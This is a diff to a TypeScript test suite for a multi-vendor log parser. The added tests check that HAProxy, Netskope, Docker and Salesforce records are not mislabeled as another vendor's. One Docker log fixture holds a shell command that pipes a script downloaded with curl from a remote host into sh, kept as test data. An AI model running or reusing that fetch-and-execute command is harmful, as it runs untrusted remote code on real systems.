@@ -4639,7 +4639,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 146;    // may only grow
+  const FIXED_FLOOR = 151;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -5987,6 +5987,88 @@ const covered = new Set<string>();
   const job: any = parseLogLine('Aug 20 09:20:11 ci-runner-07 gitlab-runner[2211]: level=warning msg="Job failed: exit status 1" job=421337 project=1811 runner=fd3aXk2q');
   ok(job?.fields?.jobId === "421337" && job?.fields?.projectId === "1811",
     `3bx: the CI job and project are pivotable, not prose (got ${JSON.stringify(job?.fields)})`);
+}
+
+// ── 3by. A parser that claims a record it cannot read ──────────────────────
+// Three of these four are the same defect: a gate wide enough to match another
+// product's record, which then reports that record under the wrong vendor's
+// name. That is worse than leaving it unparsed — an unparsed line is visibly
+// unparsed, while a mislabelled one is a confident, wrong answer.
+{
+  // `ENS ` sat in the McAfee/Trellix entry guard under /i with no left
+  // boundary, so it matched the TAIL of any word ending in "ens" before a
+  // space. An HAProxy access log ending `"POST /v1/tokens HTTP/2.0"` was
+  // claimed and rendered as `McAfee event ` — empty message, source
+  // `mcafee-ens`, category web_filtering — for a load balancer's 401.
+  const hap: any = parseLogLine('<134>Aug 20 11:18:02 lb01 haproxy[2311]: 203.0.113.44:51234 [20/Aug/2026:11:18:02.114] https-in api-backend/api-2 0/0/1/12/13 401 512 - - ---- 21/21/0/1/0 0/0 "POST /v1/tokens HTTP/2.0"');
+  ok(!/mcafee|trellix/i.test(String(hap?.source ?? "") + String(hap?.parserUsed ?? "")),
+    `3by: a word ending in "ens" is not an endpoint security product (got ${hap?.parserUsed}/${hap?.source})`);
+  ok(/401/.test(String(hap?.message ?? "")),
+    `3by: the status the load balancer returned survives (got ${hap?.message})`);
+  // A genuine ENS record must still be claimed — the boundary is the fix, not
+  // the removal.
+  const ens: any = parseLogLine('<134>Aug 20 11:19:00 epo01 EPOEvent: ProductName=ENS ThreatName="EICAR test file" ThreatType=test TargetHostName=WKS-22 TargetUserName=jrivera ThreatActionTaken=deleted');
+  ok(/mcafee|trellix|ens/i.test(String(ens?.source ?? "")),
+    `3by: a real ENS threat event is still claimed (got ${ens?.parserUsed}/${ens?.source})`);
+
+  // The Skyhigh CASB gate read "any JSON with a type, an app and a user".
+  // A Netskope DLP alert — carrying Netskope's own `ccl`, `dlp_incident_id`
+  // and `dlp_rule` — matched it and was reported as coming from Skyhigh, with
+  // `srcip` dropped on the way.
+  const ns: any = parseLogLine(JSON.stringify({ timestamp: 1787000280, alert_type: "DLP",
+    type: "nspolicy", user: "n.okafor@acme.com", srcip: "10.4.9.22", app: "Google Drive",
+    activity: "Upload", object: "customer-export.csv", dlp_rule: "PII-Block",
+    dlp_incident_id: "77", action: "block", severity: "high", ccl: "medium" }));
+  ok(/netskope/i.test(String(ns?.source ?? "")),
+    `3by: a record naming Netskope's own fields is a Netskope record (got ${ns?.parserUsed}/${ns?.source})`);
+  ok(ns?.sourceIp === "10.4.9.22",
+    `3by: srcip is where a CASB says the access came from (got ${ns?.sourceIp})`);
+  ok(/PII-Block/.test(String(ns?.message ?? "")) && /customer-export\.csv/.test(String(ns?.message ?? "")),
+    `3by: the rule that fired and the object it fired on are the record (got ${ns?.message})`);
+  // Skyhigh's own shape still parses, and an absent field is no longer rendered
+  // as a policy literally named "?".
+  const sky: any = parseLogLine(JSON.stringify({ timestamp: "2026-08-20T11:15:00Z",
+    type: "threat", service: "Office365", user: "d.park@acme.com",
+    policy_name: "Anomalous Download", severity: "high", src_ip: "203.0.113.31" }));
+  ok(/skyhigh/i.test(String(sky?.source ?? "")) && sky?.sourceIp === "203.0.113.31",
+    `3by: Skyhigh's documented shape still parses, with its address (got ${sky?.parserUsed} ip=${sky?.sourceIp})`);
+  ok(!/[="]\?["\s]|=\?$/.test(String(sky?.message ?? "")),
+    `3by: an absent field is absent, not a value of "?" (got ${sky?.message})`);
+
+  // The Apache-combined user-agent fallback accepted any trailing quoted string
+  // that merely CONTAINED "curl". A Docker exec line filed the container's
+  // command as the request's user agent.
+  const dkr: any = parseLogLine('<134>Aug 20 11:24:00 node-7 dockerd[1122]: time="2026-08-20T11:24:00.114Z" level=info msg="Container exec started" container=8f21ab9c exec=abc privileged=true user=root cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"');
+  ok(!dkr?.fields?.userAgent,
+    `3by: a shell command that mentions curl is not a user agent (got ${dkr?.fields?.userAgent})`);
+  // …and a real one is still read, or the tightening cost more than it saved.
+  const web: any = parseLogLine('<134>Aug 20 11:31:00 app-3 nginx: 10.1.1.5 - - [20/Aug/2026:11:31:00 +0000] "GET /screens HTTP/1.1" 200 91 "-" "curl/7.68.0"');
+  ok(String(web?.fields?.userAgent ?? "") === "curl/7.68.0",
+    `3by: curl/7.68.0 is still a user agent (got ${web?.fields?.userAgent})`);
+
+  // Salesforce asserted an outcome the record never stated, and dropped the one
+  // account a LoginAs is about.
+  const exp: any = parseLogLine(JSON.stringify({ EVENT_TYPE: "ReportExport",
+    TIMESTAMP_DERIVED: "2026-08-20T11:02:00.000Z", USER_ID: "005A0000001abcd",
+    USER_NAME: "cmoreno@acme.com", CLIENT_IP: "203.0.113.51", REPORT_ID: "00OA0000005xyz" }));
+  ok(!/status=ok/.test(String(exp?.message ?? "")),
+    `3by: an export that stated no status does not report status=ok (got ${exp?.message})`);
+  const las: any = parseLogLine(JSON.stringify({ EVENT_TYPE: "LoginAs",
+    TIMESTAMP_DERIVED: "2026-08-20T11:04:00.000Z", USER_ID: "005A0000001abcd",
+    USER_NAME: "admin@acme.com", DELEGATED_USER_NAME: "ceo@acme.com",
+    CLIENT_IP: "203.0.113.51", LOGIN_STATUS: "LOGIN_NO_ERROR" }));
+  ok(/ceo@acme\.com/.test(String(las?.message ?? "")) && las?.fields?.targetUser === "ceo@acme.com",
+    `3by: the account a LoginAs was performed AS is the content of the event (got ${las?.message})`);
+  ok(las?.user === "admin@acme.com",
+    `3by: the operator stays in the user column; the impersonated account is the target (got ${las?.user})`);
+  ok(las?.level === "warn",
+    `3by: an admin opening a session as another user is distinguishable from that user's own login (got ${las?.level})`);
+  // A plain login is untouched by the impersonation rule.
+  const lgn: any = parseLogLine(JSON.stringify({ EVENT_TYPE: "Login",
+    TIMESTAMP_DERIVED: "2026-08-20T11:05:00.000Z", USER_ID: "005A0000001abcd",
+    USER_NAME: "cmoreno@acme.com", CLIENT_IP: "203.0.113.51", LOGIN_STATUS: "LOGIN_NO_ERROR" }));
+  ok(lgn?.level === "info",
+    `3by: an ordinary successful login stays at info (got ${lgn?.level})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
